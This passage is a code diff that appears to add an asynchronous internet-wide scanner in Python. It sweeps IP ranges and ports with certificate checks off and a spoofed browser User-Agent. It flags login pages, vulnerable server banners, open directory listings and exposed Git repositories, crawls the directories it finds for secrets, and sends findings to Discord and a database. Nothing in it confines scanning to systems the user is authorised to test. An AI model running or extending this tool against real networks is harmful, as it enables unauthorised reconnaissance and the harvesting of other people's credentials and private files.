+                    content_type = head_response.headers.get('content-type', '').lower()
+                    allowed_types = ['html', 'text', 'plain', 'xml']
+                    if not any(ct in content_type for ct in allowed_types):
+                        return None
+            except:
+                pass  # Proceed with GET if HEAD fails
+
+            # GET request
+            async with session.get(url, timeout=timeout, allow_redirects=True, ssl=False) as response:
+                if response.status in [400, 401, 403, 404, 500, 502, 503, 504]:
+                    return None
+
+                content = await response.text()
+                soup = BeautifulSoup(content, 'html.parser')
+
+                title = soup.find('title')
+                title_text = title.get_text().strip() if title else 'No title'
+
+                # Skip default pages
+                default_titles = [
+                    'apache2 ubuntu default page', 'apache http server test page',
+                    'nginx default page', 'welcome to nginx', 'it works!',
+                    'default web site page', 'under construction', 'coming soon'
+                ]
+
+                title_lower = title_text.lower()
+                if any(default in title_lower for default in default_titles):
+                    # Still check for git exposure on default pages
+                    pass
+
+                server = response.headers.get('Server', 'Unknown')
+                vulns = check_vulnerabilities(server)
+                has_login = len(soup.find_all(attrs={'type': 'password'})) > 0
+
+                # Check for directory listing
+                text_lower = content.lower()
+                is_dir_listing = any([
+                    'index of /' in text_lower,
+                    'directory listing' in text_lower,
+                    'parent directory' in text_lower,
+                    title_lower.startswith('index of')
+                ])
+
+                # Determine category
+                category = 'website'
+                if is_dir_listing:
+                    category = 'directory_listing'
+                elif has_login:
+                    category = 'login_page'
+                elif vulns:
+                    category = 'vulnerable_service'
+
+                result = {
+                    'url': url,
+                    'ip': ip,
+                    'port': port,
+                    'title': title_text,
+                    'server': server,
+                    'content_size': len(content),
+                    'has_login': has_login,
+                    'timestamp': datetime.now().isoformat(),
+                    'is_directory_listing': is_dir_listing,
+                    'status_code': response.status,
+                    'vulnerabilities': vulns,
+                    'category': category
+                }
+
+                # Async git exposure check
+                git_exposure = await async_check_git_exposure(session, url)
+                if git_exposure and git_exposure.get('exposed'):
+                    result['git_exposure'] = git_exposure
+                    result['has_git_exposure'] = True
+                    result['category'] = 'git_exposure'
+                    self.stats['git_exposures'] += 1
+
+                    if git_exposure.get('potential_secrets'):
+                        result['secrets'] = {
+                            'total_secrets': len(git_exposure['potential_secrets']),
+                            'findings': git_exposure['potential_secrets']
+                        }
+                        result['has_secrets'] = True
+
+                # If directory listing, crawl it for interesting files
+                if is_dir_listing:
+                    print(f"[DIRECTORY] Found at {url}, crawling...")
+                    crawler = DirectoryCrawler(url)
+                    findings = crawler.crawl_directory(url)
+
+                    if findings:
+                        result['findings'] = findings
+                        result['findings_count'] = len(findings)
+
+                        # Aggregate secrets from all findings
+                        all_secrets = []
+                        for finding in findings:
+                            if finding.get('has_secrets') and finding.get('secrets'):
+                                all_secrets.extend(finding['secrets']['findings'])
+
+                        if all_secrets:
+                            result['has_secrets'] = True
+                            result['secrets'] = {
+                                'total_secrets': len(all_secrets),
+                                'findings': all_secrets
+                            }
+
+                        # Send Discord notification
+                        send_discord_notification(findings, url, vulns)
+                        self.stats['interesting_findings'] += len(findings)
+                    else:
+                        result['findings'] = []
+                        result['findings_count'] = 0
+
+                # Determine if interesting
+                has_vulns = len(vulns) > 0
+                has_git = result.get('has_git_exposure', False)
+                has_findings = result.get('findings_count', 0) > 0
+                is_interesting = has_vulns or has_login or is_dir_listing or has_git or has_findings
+
+                if not is_interesting:
+                    return None
+
+                return result
+
+        except asyncio.TimeoutError:
+            return None
+        except Exception as e:
+            return None
+
+    async def scan_target(self, session: aiohttp.ClientSession, ip: str, port: int):
+        """Scan a single IP:port target"""
+        async with self.semaphore:
+            if not self.running:
+                return None
+
+            self.stats['total_scanned'] += 1
+            self.stats['current_ip'] = ip
+
+            # Report progress periodically
+            if self.stats['total_scanned'] <= 100 or self.stats['total_scanned'] % 100 == 0:
+                if self.callback:
+                    self.callback({'type': 'stats', 'data': self.stats})
+
+            # Check if port is open
+            if await self.check_port_async(ip, port):
+                result = await self.check_website_async(session, ip, port)
+                if result:
+                    self.results.append(result)
+                    self.stats['webservers_found'] += 1
+
+                    if result.get('is_directory_listing'):
+                        self.stats['directory_listings'] += 1
+
+                    print(f"[FOUND] {result['url']} - {result['title']}")
+
+                    if result.get('has_git_exposure'):
+                        print(f"        [CRITICAL] Git repository exposed!")
+
+                    # Save to database
+                    db.save_finding(result)
+
+                    if self.callback:
+                        self.callback({'type': 'result', 'data': result})
+
+                    return result
+
+            return None
+
+    async def scan_ip_range_async(self, ip_range: str):
+        """Async scan of an IP range"""
+        if not self.running:
+            return
+
+        print(f"[ASYNC SCAN] Starting scan of {ip_range}")
+        self.stats['current_ip_range'] = ip_range
+
+        # Parse IP range
+        ips_to_scan = []
+        if '-' in ip_range:
+            start_ip, end_ip = ip_range.split('-')
+            start = ipaddress.IPv4Address(start_ip.strip())
+            end = ipaddress.IPv4Address(end_ip.strip())
+            current = start
+            while current <= end:
+                ips_to_scan.append(str(current))
+                current += 1
+        elif '/' in ip_range:
+            network = ipaddress.ip_network(ip_range.strip())
+            ips_to_scan = [str(ip) for ip in network.hosts()]
+        else:
+            ips_to_scan = [ip_range.strip()]
+
+        # Build target list
+        targets = [(ip, port) for ip in ips_to_scan for port in self.ports]
+        random.shuffle(targets)
+
+        total_checks = len(targets)
+        print(f"[INFO] Scanning {len(ips_to_scan)} IPs across {len(self.ports)} ports ({total_checks} total checks)")
+
+        # Create semaphore for concurrency control
+        self.semaphore = asyncio.Semaphore(self.max_concurrent)
+
+        # Create SSL context that ignores certificate errors
+        ssl_context = ssl.create_default_context()
+        ssl_context.check_hostname = False
+        ssl_context.verify_mode = ssl.CERT_NONE
+
+        # Create aiohttp session with connection pooling
+        connector = aiohttp.TCPConnector(
+            limit=self.max_concurrent,
+            limit_per_host=10,
+            ssl=ssl_context
+        )
+
+        async with aiohttp.ClientSession(
+            connector=connector,
+            headers={'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'}
+        ) as session:
+            # Create tasks for all targets
+            tasks = [self.scan_target(session, ip, port) for ip, port in targets]
+
+            # Run with progress
+            await asyncio.gather(*tasks, return_exceptions=True)
+
+        if self.callback:
+            self.callback({'type': 'stats', 'data': self.stats})
+
+    def scan_ip_range(self, ip_range: str, max_workers: int = 200):
+        """Synchronous wrapper for async scanning"""
+        self.max_concurrent = max_workers
+        asyncio.run(self.scan_ip_range_async(ip_range))
+
+    def scan_from_file(self, input_file: str, max_workers: int = 200):
+        """Scan IP ranges from a file using async scanning"""
+        print(f"[FILE] Reading IP ranges from {input_file}")
+        self.running = True
+        self.max_concurrent = max_workers
+
+        try:
+            with open(input_file, 'r') as f:
+                lines = f.readlines()
+
+            valid_lines = [l.strip() for l in lines if l.strip() and not l.strip().startswith('#')]
+            random.shuffle(valid_lines)
+            print(f"[INFO] Found {len(valid_lines)} IP ranges to scan (randomized order)")
+
+            for idx, line in enumerate(valid_lines, 1):
+                if not self.running:
+                    break
+                print(f"\n[{idx}/{len(valid_lines)}] Processing range: {line}")
+                self.scan_ip_range(line, max_workers)
+
+            print(f"\n[COMPLETE] Async scan finished!")
+            print(f"  Total checked: {self.stats['total_scanned']}")
+            print(f"  Webservers: {self.stats['webservers_found']}")
+            print(f"  Open directories: {self.stats['directory_listings']}")
+            print(f"  Git exposures: {self.stats['git_exposures']}")
+            print(f"  Sensitive files: {self.stats['interesting_findings']}")
+
+            Path("results").mkdir(exist_ok=True)
+            timestamp = int(time.time())
+            result_file = f'results/async_scan_{timestamp}.json'
+            with open(result_file, 'w') as f:
+                json.dump({
+                    'stats': self.stats,
+                    'results': self.results,
+                    'timestamp': datetime.now().isoformat()
+                }, f, indent=2)
+
+            print(f"\n[SAVED] Results saved to {result_file}")
+
+        except FileNotFoundError:
+            print(f"[ERROR] Input file not found: {input_file}")
+        except Exception as e:
+            print(f"[ERROR] Error reading file: {e}")
+
+    def stop(self):
+        self.running = False
+        print("[STOP] Async scan stopped")
